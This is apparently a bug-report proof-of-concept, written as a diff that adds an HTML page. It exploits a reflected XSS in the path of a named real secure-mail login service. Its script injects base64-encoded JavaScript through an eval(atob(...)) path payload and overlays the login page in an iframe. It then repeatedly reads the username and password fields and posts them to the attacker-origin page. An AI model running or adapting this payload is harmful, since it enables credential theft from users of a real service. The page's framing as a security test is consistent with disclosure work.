@@ -1,0 +1,18 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>PoC: XSS on securemail.earlywarning.com</title>
+<h2>PoC: reflected XSS on securemail.earlywarning.com/securereader (path parameter)</h2>
+<p>Security test. Use made-up values only. This page is on another origin: <b id="o"></b></p>
+<p><button id="go">1. Open the payload link</button> <button id="ctl">Control: open the same link with plain text</button></p>
+<p>2. Wait until the page shows "Your session is about to expire" (30 minutes), then press Continue or Log Out there.</p>
+<p>3. Type made-up values into the login page that follows. Don't submit it.</p>
+<h3>Received from the other window:</h3><pre id="r" style="font-size:18px">nothing yet</pre>
+<script>
+o.textContent=location.origin;
+var js='alert(document.domain);history.replaceState(0,"","/securereader/login.jsf");document.documentElement.innerHTML=\'<body style="margin:0"><iframe id="f" src="/securereader/login.jsf" style="position:fixed;top:0;left:0;width:100%;height:100%;border:0"></iframe>\';setInterval(function(){try{var w=document.getElementById("f").contentWindow,d=w.document,q=function(n){var e=d.getElementsByName(n)[0];return e?e.value:""};opener.postMessage({origin:location.origin,page:w.location.href,user:q("dialog:username"),pass:q("dialog:password")},"*")}catch(e){}},400);';
+var code=btoa(js);
+var H="https://securemail.earlywarning.com/securereader;q7zk";
+var F="width=900,height=700,left=420,top=100";
+go.onclick=function(){window.open(H+"'-eval(atob(location.hash.slice(1)))-'/login.jsf#"+code,"ewx",F)};
+ctl.onclick=function(){window.open(H+"/login.jsf#"+code,"ewc",F)};
+addEventListener("message",function(e){if(e.origin!=="https://securemail.earlywarning.com")return;r.textContent="sender origin: "+e.origin+"\n"+JSON.stringify(e.data,null,2)});
+</script>
